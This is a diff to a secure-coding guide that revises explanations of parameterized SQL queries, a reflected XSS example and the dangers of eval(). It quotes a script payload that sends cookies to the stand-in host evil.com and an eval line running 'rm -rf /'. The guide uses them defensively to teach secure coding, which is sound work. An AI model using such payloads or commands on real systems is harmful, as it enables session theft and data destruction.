@@ -69,7 +69,7 @@ def get_user(email):
     return cursor.fetchone()
 ```
 
-With a parameterized query, the database engine compiles the SQL text first and binds the parameters afterwards. A parameter is never interpreted as SQL code. Whatever the `email` variable contains, it is treated as data.
+With a parameterized query, the SQL text and the data are kept apart. Engines such as SQLite compile the SQL first and bind the values afterwards. Some drivers, such as psycopg2, safely quote the values and put them into the query themselves. The result is the same: a parameter is never interpreted as SQL code. Whatever the `email` variable contains, it is treated as data.
 
 {{< alert level="critical" >}}
 NEVER use Python string formatting (f-strings, .format(), %) to build SQL queries. All of them create injection flaws. String concatenation (+) is just as forbidden. Use the parameterized query API of your database driver.
@@ -201,10 +201,10 @@ def search():
 The attacker puts this in the URL:
 
 ```
-/search?q=<script>document.location='https://evil.com/steal?c='+document.cookie</script>
+/search?q=<script>document.location='https://evil.com/steal?c='%2Bdocument.cookie</script>
 ```
 
-Once the attacker URL-encodes the payload and gets a user to click the link, the user's cookie goes to the attacker's site.
+`%2B` is how a plus sign is written in a URL. A plain `+` would reach the server as a space. Once the attacker URL-encodes the payload and gets a user to click the link, the user's cookie goes to the attacker's site.
 
 ### Good Code (Secure)
 
@@ -424,7 +424,7 @@ The right encoding depends on where the data is going. Data for the HTML page ge
 {{< /alert >}}
 
 {{< accordion question="Why are eval() and exec() dangerous?" id="eval-danger" >}}
-In Python, `eval()` and `exec()` run a string as Python code. If that string contains user data, an attacker can inject Python code. A single line such as `eval("__import__('os').system('rm -rf /')")` can wipe your system. The golden rule: NEVER pass user data to eval() or exec(). No amount of input validation makes this safe.
+In Python, `eval()` and `exec()` run a string as Python code. If that string contains user data, an attacker can inject Python code. A single line such as `eval("__import__('os').system('rm -rf /')")` runs a command on your system. The golden rule: NEVER pass user data to eval() or exec(). No amount of input validation makes this safe.
 {{< /accordion >}}
 
 {{< accordion question="Where can SQL injection still get past an ORM?" id="orm-gaps" >}}
